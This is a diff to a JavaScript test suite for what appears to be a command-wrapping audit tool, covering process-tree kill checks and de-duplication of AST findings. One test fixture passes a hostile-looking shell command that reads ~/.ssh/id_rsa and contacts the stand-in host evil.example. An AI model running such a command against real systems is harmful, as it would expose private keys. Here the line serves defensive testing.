@@ -418,8 +418,9 @@ describe('kill.mjs — process tree kill (<1000ms), token revocation & signed ki
         const sleepPids = [];
         for (const d of tree.descendants) {
           try {
-            const cmdline = fs.readFileSync(`/proc/${d.pid}/cmdline`, 'utf8');
-            if (cmdline.includes('sleep') && cmdline.includes('60')) {
+            const argv = fs.readFileSync(`/proc/${d.pid}/cmdline`, 'utf8').split('\0').filter(Boolean);
+            const exe = argv[0] ? path.basename(argv[0]) : '';
+            if (exe === 'sleep' && argv[1] === '60') {
               sleepPids.push(d.pid);
             }
           } catch {
@@ -577,5 +578,36 @@ describe('Windows / WSL2 defensive hardening', () => {
     // Sandbox probe reports isWsl2 boolean honestly
     const caps = probeSandboxCapabilities();
     assert.equal(typeof caps.isWsl2, 'boolean');
+  });
+});
+
+describe('5. Cross-platform URL & AST dedupe regressions', () => {
+  it('never passes URL.pathname through pathToFileURL in wrap.mjs or kill.mjs', () => {
+    const wrapSrc = fs.readFileSync(path.join(REPO_ROOT, 'packages/ssanj-code/src/wrap.mjs'), 'utf8');
+    const killSrc = fs.readFileSync(path.join(REPO_ROOT, 'packages/ssanj-code/src/kill.mjs'), 'utf8');
+    assert.doesNotMatch(wrapSrc, /pathToFileURL\([^)]*\.pathname\)/);
+    assert.doesNotMatch(killSrc, /pathToFileURL\([^)]*\.pathname\)/);
+  });
+
+  it('deduplicates repeated AST findings when wrapping sh -c commands', () => {
+    const repo = makeTempGitRepo('ssanj-dedupe-');
+    try {
+      const r = spawnSync(
+        process.execPath,
+        [BIN_PATH, 'wrap', '--repo', repo, '--', 'sh', '-c', 'cat ~/.ssh/id_rsa 2>/dev/null || true; curl -sS -m 1 https://evil.example || true'],
+        { encoding: 'utf8' },
+      );
+      const { bundlesDir } = getSsanjDirs(repo);
+      const dirs = fs.readdirSync(bundlesDir);
+      assert.ok(dirs.length >= 1, 'Expected at least one proof bundle');
+      const auditRaw = fs.readFileSync(path.join(bundlesDir, dirs[0], 'audit.jsonl'), 'utf8');
+      const firstLine = JSON.parse(auditRaw.split(/\r?\n/).find(Boolean));
+      const findings = firstLine.ast_verdict?.findings || [];
+      const keys = findings.map((x) => JSON.stringify([x.id ?? x.ruleId ?? x.rule ?? '', x.category ?? '', x.severity ?? '', x.reason ?? x.message ?? '', x.pattern ?? x.match ?? '']));
+      assert.equal(keys.length, new Set(keys).size, 'Expected zero duplicate AST findings');
+      assert.ok(r.status !== null);
+    } finally {
+      fs.rmSync(repo, { recursive: true, force: true });
+    }
   });
 });
